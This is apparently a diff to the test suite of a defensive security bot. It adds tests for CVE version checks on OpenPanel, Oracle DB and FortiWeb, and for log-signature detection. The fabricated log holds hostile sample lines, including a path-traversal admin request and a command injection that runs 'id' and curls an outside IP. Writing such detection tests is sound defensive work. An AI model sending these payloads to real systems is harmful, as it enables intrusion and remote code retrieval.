@@ -21,10 +21,13 @@ from enixera_sec_bot.core.db_adapter import (
 from enixera_sec_bot.core.env_vault import EnvVault
 from enixera_sec_bot.core.host_audit import (
     audit_config_directory,
+    evaluate_fortiweb_version_cve,
     evaluate_k8s_version_cve,
     evaluate_nemesiis_posture,
     evaluate_nginx_version_cve,
+    evaluate_openpanel_version_cve,
     evaluate_openssh_version_cve,
+    evaluate_oracle_db_version_cve,
     evaluate_postgres_version_cve,
     evaluate_redis_version_cve,
 )
@@ -483,5 +486,66 @@ def test_nemesiis_autohunt_iocs_kb_and_web_config(tmp_path: Path) -> None:
     )
     s_ids = {f["id"] for f in snap["all_findings"]}
     assert {"SG-IIS-AUTOHUNT-ADMIN", "SG-IIS-AUTOHUNT-TASK", "SG-IIS-NEMESIIS-URLLINEPRAGMAS"}.issubset(s_ids)
+
+
+def test_dec22_kev_enterprise_cves(tmp_path: Path) -> None:
+    # 1. Version evaluators (vulnerable vs patched)
+    assert evaluate_openpanel_version_cve("3.37.9", "panel-01")
+    assert evaluate_openpanel_version_cve("3.38.0", "panel-01") == []
+
+    assert evaluate_oracle_db_version_cve("Oracle Database 19.32.0", "ora-19")
+    assert evaluate_oracle_db_version_cve("Oracle Database 19.33.0", "ora-19") == []
+    assert evaluate_oracle_db_version_cve("Oracle Database 23.26.3", "ora-23")
+    assert evaluate_oracle_db_version_cve("Oracle Database 23.26.4", "ora-23") == []
+
+    assert evaluate_fortiweb_version_cve("FortiWeb v8.0.5", "fw-01")
+    assert evaluate_fortiweb_version_cve("FortiWeb v8.0.6", "fw-01") == []
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.6.9", "fw-02")
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.6.10", "fw-02") == []
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.4.13", "fw-03")
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.4.14", "fw-03") == []
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.2.12", "fw-04")
+    assert evaluate_fortiweb_version_cve("FortiWeb v7.2.13", "fw-04") == []
+
+    # 2. All 6 new log detection signatures
+    kev_log = tmp_path / "kev_dec22.log"
+    kev_log.write_text(
+        "openpanel: webhook template evaluation accessed globalThis constructor process.env\n"
+        "tnslsnr: XDB HTTP overflow ORA-07445 core dumped\n"
+        "fwbcgi: GET /api/v2.0/cmdb/system/admin/../../auth_bypass\n"
+        "%ASA-3-000001: webvpn buffer overflow traceback core dump\n"
+        "micollab: GET /npm/../cmd=id;curl http://198.51.100.8/s\n"
+        "onlyoffice: __VIEWSTATE deserialization error 500\n",
+        encoding="utf-8",
+    )
+    hunt = scan_log_paths([str(kev_log)], enrich_catalog=False)
+    sig_ids = {f["id"] for f in hunt["findings"]}
+    assert {
+        "SG-OPENPANEL-SANDBOX-ESCAPE",
+        "SG-ORACLE-XDB-24SHELL",
+        "SG-FORTIWEB-AUTH-BYPASS",
+        "SG-CISCO-ASA-VPN-OVERFLOW",
+        "SG-MITEL-MICOLLAB-CMD",
+        "SG-ENTERPRISE-AUTH-RCE",
+    }.issubset(sig_ids)
+
+    # 3. End-to-end snapshot analyzer hooks & version
+    snap = analyze_snapshot(
+        {
+            "hostname": "ent-edge-22",
+            "os": "Linux",
+            "openpanel_version": "3.37.2",
+            "oracle_version": "23.26.2",
+            "fortiweb_version": "7.6.8",
+        },
+        server_profile="web-api",
+    )
+    assert snap["agent"] == "enixera-sec-bot/0.5.2"
+    snap_ids = {f["id"] for f in snap["all_findings"]}
+    assert {
+        "SG-CVE-2026-156530-OPENPANEL",
+        "SG-CVE-2026-127507-ORACLE",
+        "SG-CVE-2026-142383-FORTIWEB",
+    }.issubset(snap_ids)
 
 
